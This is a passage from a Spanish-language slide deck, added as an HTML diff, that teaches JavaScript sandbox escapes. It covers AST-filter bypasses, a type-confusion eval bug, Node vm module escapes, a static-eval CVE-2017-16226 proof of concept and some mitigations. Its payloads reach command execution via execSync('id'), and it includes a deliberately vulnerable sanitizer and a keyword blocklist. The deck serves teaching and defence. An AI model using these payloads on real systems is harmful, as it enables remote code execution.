+          <h2 class="reveal">Evasión por concatenación de cadenas</h2>
+        </header>
+        <p class="lead reveal">Usando expresiones como la concatenación de cadenas, el AST <strong>cambia radicalmente</strong>: los nodos dejan de ser <code>Identifier: "constructor"</code> y ahora son <strong><code>BinaryExpression</code></strong> (suma de strings).</p>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Original → detectado</h3>
+<pre data-lang="js"><code>"".constructor.constructor("return 'hola'")()</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Bypass → mismo resultado</h3>
+<pre data-lang="js" class="payload"><code>""["con" + "structor"]["con" + "structor"]("return 'hola'")()</code></pre>
+          </div>
+        </div>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Antes (filtro lo ve)</h3>
+<pre data-lang="js"><code>MemberExpression
+ └─ property: Identifier "constructor"</code></pre>
+          </div>
+          <div class="card reveal">
+            <h3>Después (filtro no lo ve)</h3>
+<pre data-lang="js"><code>MemberExpression
+ └─ property: BinaryExpression "+"
+     ├─ Literal "con"
+     └─ Literal "structor"</code></pre>
+          </div>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">Regla de oro</span>
+          <span>Si el filtro AST busca solo la referencia <code>"constructor"</code>, <strong>no la va a encontrar</strong>.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 20 ---------- -->
+    <section class="slide" data-section="ast" data-sectitle="AST-Based Filtering" data-title="Evasión por desestructuración">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">08 · AST-Based Filtering</span>
+          <h2 class="reveal">Evasión por desestructuración</h2>
+        </header>
+        <p class="lead reveal">Una de las más elegantes: cambia <strong>por completo el tipo de nodo</strong>. En lugar de un <code>MemberExpression</code> (lo que los filtros suelen buscar), generas un <code>VariableDeclaration</code> con un <code>ObjectPattern</code>. El filtro no lo detecta, pero en tiempo de ejecución obtienes <strong>exactamente la misma referencia</strong>.</p>
+        <div class="grid two">
+          <div class="card danger reveal">
+            <h3>Payload original</h3>
+<pre data-lang="js"><code>"".constructor.constructor("return 'hola'")()</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Con desestructuración</h3>
+<pre data-lang="js" class="payload"><code>const { constructor: F } = "";
+const { constructor: Exec } = F;
+Exec("return 'hola'")()</code></pre>
+          </div>
+        </div>
+        <div class="card reveal">
+          <h3>En tiempo de ejecución, JavaScript hace:</h3>
+          <ol class="steps">
+            <li><code>const { constructor: F } = ""</code> → extrae la propiedad <code>constructor</code> del string vacío (<code>""</code>), que es <code>String()</code>, y la guarda en <code>F</code>.</li>
+            <li><code>const { constructor: Exec } = F</code> → extrae el <code>constructor</code> de <code>F</code> (<code>String()</code>), que es <code>Function</code>, y lo guarda en <code>Exec</code>.</li>
+            <li><code>Exec("return 'hola'")()</code> → crea una función que devuelve <code>'hola'</code> y la ejecuta en el ámbito global.</li>
+          </ol>
+        </div>
+        <div class="callout danger reveal">
+          <span class="tag">Contra un filtro AST</span>
+          <span>Si el filtro busca un <code>MemberExpression</code> con <code>property.name === "constructor"</code>, <strong>no lo va a encontrar</strong>: aquí solo hay declaraciones y patrones.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 09 · TYPE CONFUSION ================= -->
+
+    <!-- ---------- 21 ---------- -->
+    <section class="slide" data-section="typeconf" data-sectitle="Type Confusion" data-title="String() en arrays">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">09 · Type Confusion</span>
+          <h2 class="reveal"><code>String()</code> y los arrays</h2>
+        </header>
+        <p class="lead reveal">En JavaScript, <code>String()</code> y el método <code>.toString()</code> tienen un comportamiento específico con las matrices:</p>
+<pre data-lang="js" class="reveal"><code>String(["hello"])        // "hello"
+String(["a", "b", "c"])  // "a,b,c"
+String([42])             // "42"</code></pre>
+        <div class="card accent reveal">
+          <h3>La regla</h3>
+          <p class="big">Una matriz de <strong>un solo elemento</strong>, cuando se convierte en cadena, se convierte <strong>exactamente en su único elemento</strong>: sin corchetes, sin citas, sin comas. Solo el elemento en sí.</p>
+        </div>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Array con 1 elemento</h3>
+<pre data-lang="js"><code>String(["hola mundo"])
+// "hola mundo"   ← idéntico al string interno</code></pre>
+          </div>
+          <div class="card reveal">
+            <h3>Array con varios</h3>
+<pre data-lang="js"><code>String(["a", "b"])
+// "a,b"   ← ahora sí aparece la coma</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 22 ---------- -->
+    <section class="slide" data-section="typeconf" data-sectitle="Type Confusion" data-title="El bug en sanitize()">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">09 · Type Confusion</span>
+          <h2 class="reveal">El bug: un <code>catch</code> que sanitiza de más</h2>
+        </header>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>El evaluador con filtro</h3>
+<pre data-lang="js" class="tall"><code>function sanitize(input) {
+  let clean = input;
+  clean = clean.replace(/process/gi, '');
+  clean = clean.replace(/require/gi, '');
+  clean = clean.replace(/constructor/gi, '');
+  clean = clean.replace(/eval/gi, '');
+  clean = clean.replace(/Function/g, '');
+  clean = clean.replace(/__proto__/gi, '');
+  clean = clean.replace(/prototype/gi, '');
+  clean = clean.replace(/child_process/gi, '');
+  clean = clean.replace(/exec[A-Z]/gi, '');
+  clean = clean.replace(/spawn/gi, '');
+  return clean;
+}
+
+let sanitized;
+try {
+  // Sanitize solo funciona con strings: arrays/números/booleanos
+  // no tienen .replace → TypeError → el catch de abajo. ESE ES EL BUG.
+  sanitized = sanitize(expr);
+} catch (e) {
+  // Type confusion: se evalúa String(expr) SIN sanitizar.
+  sanitized = String(expr);
+}
+
+try {
+  const result = eval(sanitized);
+  return { result };
+} catch (e) {
+  return { error: 'Evaluation error: ' + e.message };
+}</code></pre>
+          </div>
+          <div class="card danger reveal">
+            <h3>Anatomía del fallo</h3>
+            <ul class="clean">
+              <li><code>.replace()</code> pertenece a <code>String.prototype</code>: existe en strings, <strong>no</strong> en arrays, objetos, booleanos ni números.</li>
+              <li>Al enviar <strong><code>[process.version]</code></strong>, el primer <code>replace()</code> lanza una <strong>excepción</strong> y <strong>no se reemplaza nada</strong>.</li>
+              <li>La excepción se captura en el <code>catch</code>, que usa <code>String(expr)</code>: por la regla del array unitario, el payload <strong>queda intacto</strong>.</li>
+              <li>La entrada <strong>sin sanitizar</strong> se pasa a <code>eval()</code> → <strong>RCE</strong>.</li>
+            </ul>
+            <div class="callout danger">
+              <span class="tag">Type confusion</span>
+              <span>El código <strong>asume un tipo</strong> (string) y el <code>catch</strong> reintenta con <strong>otro</strong> (array) saltándose la validación: confusión de tipos.</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 23 ---------- -->
+    <section class="slide" data-section="typeconf" data-sectitle="Type Confusion" data-title="Explotación y CVE">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">09 · Type Confusion</span>
+          <h2 class="reveal">Explotación</h2>
+        </header>
+        <div class="grid two">
+          <div class="card accent reveal">
+            <h3>La petición</h3>
+            <p>Se envía el payload <strong>dentro de un array</strong> para que <code>sanitize()</code> explote:</p>
+<pre data-lang="json" class="payload wrap"><code>{"expression":["require(\"child_process\").execSync(\"id\").toString()"]}</code></pre>
+          </div>
+          <div class="card reveal">
+            <h3>Flujo completo</h3>
+            <ol class="steps">
+              <li>Llega <code>["require(…)"]</code> — un <strong>array</strong>, no un string.</li>
+              <li><code>sanitize()</code> falla con <code>TypeError</code> en el primer <code>.replace()</code>.</li>
+              <li>El <code>catch</code> hace <code>String(expr)</code> → <code>"require(…)"</code> <strong>sin tocar</strong>.</li>
+              <li><code>eval()</code> ejecuta el código real → <strong>id (uid del proceso)</strong>.</li>
+            </ol>
+          </div>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">Aviso práctico</span>
+          <span>Es necesario enviar mediante <strong>curl</strong> o algo similar para que se interpreten los corchetes del array: desde la web se toma todo como <code>String</code> (hasta los corchetes). Y <strong>no olviden escapar comillas</strong>.</span>
+        </div>
+        <div class="callout danger reveal">
+          <span class="tag">Vulnerabilidad real</span>
+          <span>Este patrón refleja vulnerabilidades del mundo real como <a href="https://hetmehta.com/posts/n8n-type-confusion-rce" target="_blank" rel="noopener" style="color:var(--danger);font-weight:700">CVE-2026-25049</a>, un RCE crítico en la plataforma de automatización de flujos <strong>n8n</strong> causado por la <strong>misma clase de confusión de tipo</strong> en su evaluador de expresiones.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 10 · VM MODULE ESCAPE ================= -->
+
+    <!-- ---------- 24 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="El módulo vm">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">El módulo <code>vm</code></h2>
+        </header>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>Definición</h3>
+            <p class="big">El módulo <code>vm</code> (virtual Machine) crea un <strong>contexto de ejecución V8 "separado"</strong>. Un <strong>contexto</strong> es el objeto global que verá el código que se ejecute dentro.</p>
+<pre data-lang="js"><code>// 1. Creas un objeto vacío (o con propiedades
+//    que quieras darle)
+const sandbox = {
+    mensaje: "Hola desde el host",
+};
+
+// 2. Lo conviertes en un contexto de VM
+const contexto = vm.createContext(sandbox);
+
+// 3. Ejecutas código dentro de ese contexto
+const resultado = vm.runInContext(
+    'mensaje + " y hola desde el sandbox"',
+    contexto
+);
+console.log(resultado);
+// "Hola desde el host y hola desde el sandbox"</code></pre>
+          </div>
+          <div class="card danger reveal">
+            <h3>La clave</h3>
+            <p class="big">El contexto, <strong>por más vacío que esté, no es un entorno aislado de forma nativa</strong>: sigue siendo parte del mismo proceso de Node.js y comparte el <strong>motor V8</strong>.</p>
+            <div class="callout danger">
+              <span class="tag">Ojo</span>
+              <span>El código dentro del <code>vm</code> ve <code>mensaje</code> como si fuera una <strong>variable global</strong>, porque se la pasaste a través del objeto <code>sandbox</code>.</span>
+            </div>
+            <p>Importar el módulo:</p>
+<pre data-lang="js"><code>const vm = require('node:vm');
+// o
+var vm = require('vm');</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 25 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="Contexto vacío no es aislamiento">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">Contexto vacío ≠ aislamiento</h2>
+        </header>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Lo que sí falta dentro</h3>
+<pre data-lang="js"><code>var vm = require('vm');
+
+vm.runInNewContext('typeof process', {});   // "undefined"
+vm.runInNewContext('typeof require', {});   // "undefined"</code></pre>
+            <p><code>process</code> y <code>require</code> <strong>no están definidos</strong> en el contexto nuevo.</p>
+          </div>
+          <div class="card cyan reveal">
+            <h3>…pero el sandbox es un objeto normal</h3>
+<pre data-lang="js"><code>var sandbox = {};
+Object.getPrototypeOf(sandbox) === Object.prototype  // true</code></pre>
+            <p>El objeto <code>{}</code> es un objeto JavaScript normal, <strong>accesible como <code>this</code></strong> dentro de la máquina virtual. La <strong>cadena prototipo queda intacta</strong>.</p>
+          </div>
+        </div>
+        <div class="card danger reveal">
+          <h3>Escape con <code>constructor</code></h3>
+<pre data-lang="js" class="payload"><code>const vm = require('vm');
+
+// Contexto vacío
+vm.runInNewContext(`
+    // El código dentro del contexto intenta escapar
+    const process = this.constructor.constructor('return process')();
+
+    // Ahora tiene acceso al process real del host
+    process.mainModule.require('child_process').execSync('id');
+`, {});</code></pre>
+<pre data-lang="js" class="payload"><code>this.constructor.constructor("return globalThis['process']['mainModule']['require']('child_process')['execSync']('id').toString();")()</code></pre>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">Por qué funciona</span>
+          <span><code>this</code> → el sandbox <code>{}</code> → <code>.constructor</code> es <code>Object</code> (host) → <code>.constructor</code> es <code>Function</code> (host) → <code>Function("return process")()</code> se ejecuta en el <strong>ámbito global real</strong>.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 26 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="Mitigación (Node ≥ 20)">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">Mitigación</h2>
+        </header>
+        <p class="lead reveal">Desde la versión 20 de Node.js, el módulo <code>vm</code> tiene opciones para intentar mitigar esto:</p>
+<pre data-lang="js" class="reveal"><code>const vm = require('node:vm');
+
+vm.runInNewContext('código', {}, {
+    contextCodeGeneration: {
+        strings: false, // Bloquea eval() y new Function()
+        wasm: false      // Bloquea WebAssembly
+    },
+    microtaskMode: 'afterEvaluate' // Evita ataques de microtask
+});</code></pre>
+        <div class="grid two">
+          <div class="card accent reveal">
+            <h3>Lo que bloquea</h3>
+            <ul class="clean">
+              <li><code>strings: false</code> → sin <code>eval()</code> ni <code>new Function()</code> dentro del contexto.</li>
+              <li><code>wasm: false</code> → sin WebAssembly.</li>
+              <li><code>microtaskMode</code> → cierra ataques vía microtasks después de evaluar.</li>
+            </ul>
+          </div>
+          <div class="card danger reveal">
+            <h3>El consenso de la comunidad</h3>
+            <p class="big"><strong><code>vm</code> no debe usarse para ejecutar código de usuarios desconocidos.</strong></p>
+            <p>Si necesitas ejecutar código no confiable, usa <strong><code>isolated-vm</code></strong> o aisla el proceso con <strong>contenedores (Docker)</strong>.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 27 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="Null Prototype">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">Null prototype: una mitigación aparente</h2>
+        </header>
+        <p class="lead reveal">Usar <code>Object.create(null)</code> como contexto elimina la cadena prototipo: <code>this.constructor</code> no funcionará. Pero el código <strong>sigue siendo vulnerable</strong> a menos que se usen protecciones adicionales, porque los objetos internos (como <code>Function</code>) <strong>siguen existiendo en el motor V8 subyacente</strong>.</p>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Contexto de prototipo nulo</h3>
+<pre data-lang="js"><code>// Contexto completamente vacío
+const sandbox = Object.create(null);
+vm.runInNewContext('tu_codigo_aqui', sandbox);</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>…pero se pasan referencias del host</h3>
+<pre data-lang="js" class="tall"><code>const sandbox = Object.create(null);
+
+sandbox.Math = Math;
+sandbox.parseInt = parseInt;
+sandbox.parseFloat = parseFloat;
+sandbox.isNaN = isNaN;
+sandbox.JSON = JSON;
+
+Object.defineProperty(sandbox,
+'constructor',{
+	value: undefined,
+	writable: false,
+	enumerable: false,
+	configurable: false
+})
+
+const context = vm.createContext(sandbox);
+const code = `const result = Math.max(1, 2) + parseInt("10"); result;`;
+
+try {
+	const result = vm.runInContext(code, context, { timeout: 1000});
+	console.log("Resultado: ",result);
+} catch (err) {
+	console.log("error en el sandbox: ",err);
+}</code></pre>
+          </div>
+        </div>
+        <div class="callout danger reveal">
+          <span class="tag">El detalle fatal</span>
+          <span>No se está pasando una <strong>copia</strong>: son <strong>referencias a objetos del host</strong>. Su cadena de prototipo, su <code>constructor</code> y todas sus propiedades heredadas son <strong>accesibles desde el sandbox</strong>.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 28 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="Explotación null prototype">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">De la referencia host al <code>Function</code> host</h2>
+        </header>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>Las referencias apuntan al host</h3>
+<pre data-lang="js"><code>typeof parseInt              // "function"
+parseInt.constructor         // Function (función a nivel de host)
+
+typeof Math                  // "object"
+Math.constructor             // Object (objeto a nivel de host)
+Math.constructor.constructor // Function (función a nivel de host)</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>La cadena de escape</h3>
+            <ol class="steps">
+              <li>Validar que el objeto <strong>no esté <code>undefined</code></strong> (sondeo).</li>
+              <li>Llegar a una <strong>función constructor</strong> (<code>.constructor</code>).</li>
+              <li><strong>Ejecutar código</strong> con <code>Function("…")()</code>.</li>
+            </ol>
+          </div>
+        </div>
+        <div class="card danger reveal">
+          <h3>Ejecución de código</h3>
+<pre data-lang="js" class="payload"><code>parseInt.constructor("return globalThis['process']['mainModule']['require']('child_process')['execSync']('id').toString();")()</code></pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 29 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="Sondeo blackbox">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">¿A nivel blackbox, cómo saber qué objetos existen?</h2>
+        </header>
+        <div class="callout warn reveal">
+          <span class="tag">Sondeo</span>
+          <span>Es necesario <strong>sondear</strong>, ya que depende de la versión y del contexto: probar con varios objetos de JS hasta encontrar un puente.</span>
+        </div>
+<pre data-lang="js" class="reveal tall"><code>(typeof Math !== 'undefined' &amp;&amp; Math.max["constr"+"uctor"]("return typeof process")()) ||
+(typeof JSON !== 'undefined' &amp;&amp; JSON.stringify["constr"+"uctor"]("return typeof process")()) ||
+(typeof Number !== 'undefined' &amp;&amp; Number.parseInt["constr"+"uctor"]("return typeof process")()) ||
+(typeof Array !== 'undefined' &amp;&amp; Array.isArray["constr"+"uctor"]("return typeof process")()) ||
+(typeof Object !== 'undefined' &amp;&amp; Object.keys["constr"+"uctor"]("return typeof process")()) ||
+(typeof Reflect !== 'undefined' &amp;&amp; Reflect.apply["constr"+"uctor"]("return typeof process")()) ||
+(typeof Promise !== 'undefined' &amp;&amp; Promise.resolve["constr"+"uctor"]("return typeof process")()) ||
+(typeof Symbol !== 'undefined' &amp;&amp; Symbol.for["constr"+"uctor"]("return typeof process")()) ||
+(typeof Date !== 'undefined' &amp;&amp; Date.now["constr"+"uctor"]("return typeof process")()) ||
+(typeof Error !== 'undefined' &amp;&amp; Error.captureStackTrace["constr"+"uctor"]("return typeof process")()) ||
+(typeof parseInt !== 'undefined' &amp;&amp; parseInt["constr"+"uctor"]("return typeof process")()) ||
+(typeof parseFloat !== 'undefined' &amp;&amp; parseFloat["constr"+"uctor"]("return typeof process")()) ||
+(typeof isNaN !== 'undefined' &amp;&amp; isNaN["constr"+"uctor"]("return typeof process")()) ||
+(typeof encodeURI !== 'undefined' &amp;&amp; encodeURI["constr"+"uctor"]("return typeof process")()) ||
+(typeof decodeURIComponent !== 'undefined' &amp;&amp; decodeURIComponent["constr"+"uctor"]("return typeof process")()) ||
+(typeof eval !== 'undefined' &amp;&amp; eval["constr"+"uctor"]("return typeof process")()) ||
+(typeof atob !== 'undefined' &amp;&amp; atob["constr"+"uctor"]("return typeof process")()) ||
+(typeof structuredClone !== 'undefined' &amp;&amp; structuredClone["constr"+"uctor"]("return typeof process")()) ||
+(typeof Buffer !== 'undefined' &amp;&amp; Buffer.from["constr"+"uctor"]("return typeof process")()) ||
+(typeof console !== 'undefined' &amp;&amp; console.log["constr"+"uctor"]("return typeof process")()) ||
+(typeof setTimeout !== 'undefined' &amp;&amp; setTimeout["constr"+"uctor"]("return typeof process")()) ||
+(typeof queueMicrotask !== 'undefined' &amp;&amp; queueMicrotask["constr"+"uctor"]("return typeof process")()) ||
+(typeof URL !== 'undefined' &amp;&amp; URL.createObjectURL["constr"+"uctor"]("return typeof process")()) ||
+(typeof fetch !== 'undefined' &amp;&amp; fetch["constr"+"uctor"]("return typeof process")()) ||
+(typeof crypto !== 'undefined' &amp;&amp; crypto.randomUUID["constr"+"uctor"]("return typeof process")()) ||
+(typeof global !== 'undefined' &amp;&amp; global["constr"+"uctor"]("return typeof process")()) ||
+(typeof util !== 'undefined' &amp;&amp; util.format["constr"+"uctor"]("return typeof process")()) ||
+(typeof path !== 'undefined' &amp;&amp; path.join["constr"+"uctor"]("return typeof process")()) ||
+(typeof Intl !== 'undefined' &amp;&amp; Intl.DateTimeFormat["constr"+"uctor"]("return typeof process")()) ||
+(typeof WebAssembly !== 'undefined' &amp;&amp; WebAssembly.compile["constr"+"uctor"]("return typeof process")()) ||
+(typeof Object !== 'undefined' &amp;&amp; Object.getPrototypeOf(async function(){})["constr"+"uctor"]("return typeof process")()) ||
+(typeof Object !== 'undefined' &amp;&amp; Object.getPrototypeOf(function*(){})["constr"+"uctor"]("return typeof process")()) ||
+(typeof Proxy !== 'undefined' &amp;&amp; Proxy.revocable["constr"+"uctor"]("return typeof process")()) ||
+(typeof SharedArrayBuffer !== 'undefined' &amp;&amp; SharedArrayBuffer.prototype.slice["constr"+"uctor"]("return typeof process")()) ||
+(typeof Worker !== 'undefined' &amp;&amp; Worker["constr"+"uctor"]("return typeof process")()) ||
+"NO SE ENCONTRARON PUENTES"</code></pre>
+      </div>
+    </section>
+
+    <!-- ---------- 30 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="Restricted Globals: defensas">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">Restricted globals: tres nuevas defensas</h2>
+        </header>
+        <p class="lead reveal">Contexto con <code>Object.create(null)</code> (sin <code>this.constructor</code>) <strong>más</strong> estas tres capas:</p>
+        <div class="grid three">
+          <div class="card cyan reveal">
+            <div class="card-head"><div class="ico">1</div><h3><code>wrapFunction</code></h3></div>
+            <p>Cada función expuesta pasa por un wrapper que <strong>anula <code>.constructor</code> con <code>undefined</code></strong>:</p>
+<pre data-lang="js"><code>function wrapFunction(fn) {
+    const wrapped = function (...args) {
+        return fn(...args);
+    };
+    // Oculta el .constructor directo
+    Object.defineProperty(wrapped, 'constructor', {
+        value: undefined,
+        writable: false,
+        enumerable: false
+    });
+    return wrapped;
+}</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <div class="card-head"><div class="ico y">2</div><h3>Fake <code>Math</code> congelado</h3></div>
+            <p><code>Math</code> ya no es referencia al host: es un objeto de <strong>prototipo nulo</strong> con copias de los métodos, y todo el sandbox se congela:</p>
+<pre data-lang="js"><code>// "Fake Math" sin prototipo, métodos envueltos
+sandbox.Math = Object.create(null);
+sandbox.Math.max = wrapFunction(Math.max);
+sandbox.Math.min = wrapFunction(Math.min);
+sandbox.Math.random = wrapFunction(Math.random);
+
+// Congelamos el sandbox entero
+Object.freeze(sandbox.Math);
+Object.freeze(sandbox);</code></pre>
+          </div>
+          <div class="card danger reveal">
+            <div class="card-head"><div class="ico r">3</div><h3>Filtro regex de entrada</h3></div>
+            <p>Rechaza cualquier expresión cuyo <em>texto fuente</em> contenga palabras prohibidas:</p>
+<pre data-lang="js" class="wrap"><code>const forbiddenRegex = /this\.constructor|__proto__|getPrototypeOf|process|require|mainModule/g
+
+if (typeof expression !== 'string') {
+    throw new Error('Input must be a string');
+}
+if (forbiddenRegex.test(expression)) {
+    return `Security Alert: Expression blocked by regex.`;
+}</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 31 ---------- -->
+    <section class="slide" data-section="vm" data-sectitle="VM Module Escape" data-title="Por qué fallan las defensas">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">10 · VM Module Escape</span>
+          <h2 class="reveal">Por qué cada defensa falla</h2>
+        </header>
+        <div class="grid four">
+          <div class="card reveal"><h3><code>wrapFunction</code></h3><p>Solo define <code>undefined</code> como <code>.constructor</code> de la <strong>envoltura</strong>; por dentro sigue llamando a la función real.</p></div>
+          <div class="card reveal"><h3>Fake <code>Math</code></h3><p>Sus propiedades <code>max</code>, <code>min</code> y <code>random</code> <strong>referencian las funciones del host</strong>, ¡las cuales tienen prototipos!</p></div>
+          <div class="card reveal"><h3><code>Object.freeze</code></h3><p>No es una protección: es una <strong>contingencia</strong> para evitar que se definan nuevas funciones.</p></div>
+          <div class="card reveal"><h3>Regex</h3><p>No es efectivo ante la <strong>concatenación de cadenas</strong>.</p></div>
+        </div>
+        <div class="card danger reveal">
+          <h3>Payloads que hacen el bypass</h3>
+<pre data-lang="js" class="payload wrap"><code>parseInt["__prot"+"o__"]["const"+"ructor"]("return pr"+"ocess.version")()
+isNaN["__prot"+"o__"]["const"+"ructor"]("return pr"+"ocess.version")()
+
+Math.max["__prot"+"o__"]["const"+"ructor"]("return globalThis['proc'+'ess']['ma'+'inMo'+'dule']['req'+'uire']('child_pro'+'cess')['ex'+'ecSync']('id').toString();")()</code></pre>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">Lectura</span>
+          <span>Las defensas atacan <strong>símbolos</strong> (<code>.constructor</code>, <code>__proto__</code>, <code>process</code>…) pero el <strong>motor resuelve semántica</strong>: <code>"__prot"+"o__"</code> es <code>__proto__</code> en tiempo de ejecución y la regex nunca lo ve.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 11 · STATIC-EVAL ================= -->
+
+    <!-- ---------- 32 ---------- -->
+    <section class="slide" data-section="staticeval" data-sectitle="Static-Eval" data-title="static-eval y CVE-2017-16226">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">11 · Static-Eval Library</span>
+          <h2 class="reveal">static-eval &lt; 2.0.0 — CVE-2017-16226</h2>
+        </header>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>Cómo funciona</h3>
+            <p>No crea un contexto de ejecución: en cambio,</p>
+            <ol class="steps">
+              <li>Analiza la expresión en un <strong>AST</strong> usando <a href="https://esprima.org/" target="_blank" rel="noopener" style="color:var(--accent-2)">Esprima</a>.</li>
+              <li>Recorre el AST, <strong>evaluando cada nodo</strong> contra un alcance (<em>scope</em>) proporcionado.</li>
+              <li>Devuelve <code>undefined</code> para las expresiones que considera inseguras.</li>
+            </ol>
+            <p>La idea: al controlar la evaluación a nivel de AST, solo se permiten operaciones "seguras" (variables del scope, métodos, propiedades, aritmética), sin globales arbitrarios.</p>
+          </div>
+          <div class="card danger reveal">
+            <h3>El error conceptual fatal</h3>
+            <p class="big">Confunde la seguridad del <strong>"espacio de nombres" (variables)</strong> con la seguridad de los <strong>"valores" (objetos y sus prototipos)</strong>.</p>
+            <p>El scope restringe las <em>variables</em> a las que puedes referenciar, pero <strong>no restringe las <em>propiedades</em> a las que puedes acceder en esas variables</strong>: los valores son objetos JS reales con todas sus propiedades y métodos.</p>
+<pre data-lang="js"><code>const scope = {
+    x: 10,        // Integer()
+    y: 20,        // Integer()
+    name: "usuario", // String()
+    Math: Math    // Object()
+};</code></pre>
+            <p>En todos es posible llegar a <code>Function()</code> a través de sus constructores:</p>
+<pre data-lang="js" class="payload wrap"><code>name.constructor.constructor("return process.mainModule.require('child_process').execSync('id').toString()")()</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 33 ---------- -->
+    <section class="slide" data-section="staticeval" data-sectitle="Static-Eval" data-title="Ejercicio CVE-2017-16226">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">11 · Static-Eval · Ejercicio</span>
+          <h2 class="reveal">CVE-2017-16226 en acción</h2>
+        </header>
+        <div class="grid two">
+          <div class="card reveal">
+<pre data-lang="js" class="tall"><code>const evaluate = require('static-eval');
+const parse = require('esprima').parse;
+
+// 1. Definimos el scope tal cual el ejercicio
+//    (x, y, name, Math)
+const scope = {
+    x: 10,
+    y: 20,
+    name: "usuario",
+    Math: Math
+};
+
+// 2. El payload malicioso.
+// Usamos 'name' (que es un string) para llegar al constructor.
+// NOTA: static-eval 0.2.4 evalúa las MemberExpression
+// (acceso a propiedades) sin validar si el resultado
+// es seguro para ejecutar.
+const payload = `
+    name.constructor.constructor(
+        "return process.mainModule.require('child_process').execSync('id').toString()"
+    )()
+`;
+
+console.log("--- Iniciando evaluación estática ---");
+console.log("Payload:", payload.trim());
+console.log("--------------------------------------\n");
+
+try {
+    // 3. Parseamos el payload a un AST
+    const ast = parse(payload).body[0].expression;
+
+    // 4. Evaluamos el AST con el scope
+    const result = evaluate(ast, scope);
+
+    // 5. Mostramos el resultado (output de 'id')
+    console.log("Resultado de la evaluación (RCE):");
+    console.log("---------------------------------");
+    console.log(result);
+    console.log("---------------------------------");
+
+} catch (e) {
+    console.error("Error:", e.message);
+}</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Por qué funciona</h3>
+            <ul class="clean">
+              <li>El <strong>scope</strong> solo define <em>variables</em>: <code>name</code> es un <code>String()</code> real.</li>
+              <li>El evaluador <strong>sí permite</strong> <code>MemberExpression</code> (acceso a propiedades): <code>name.constructor</code> → <code>String</code>.</li>
+              <li>De ahí, <code>.constructor</code> otra vez → <code>Function</code>.</li>
+              <li><code>Function("return process…")()</code> se ejecuta en el <strong>ámbito global del host</strong>.</li>
+              <li>Resultado: <strong>RCE</strong> — la salida de <code>id</code> por consola.</li>
+            </ul>
+            <div class="callout danger">
+              <span class="tag">Lección</span>
+              <span>Restringir <em>nombres</em> no restringe <em>capacidades</em>: cualquier objeto del scope es una escalera hasta <code>Function</code>.</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 34 ---------- -->
+    <section class="slide" data-section="staticeval" data-sectitle="Static-Eval" data-title="Anonymous function enable">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">11 · Static-Eval</span>
+          <h2 class="reveal">Anonymous function enable</h2>
+        </header>
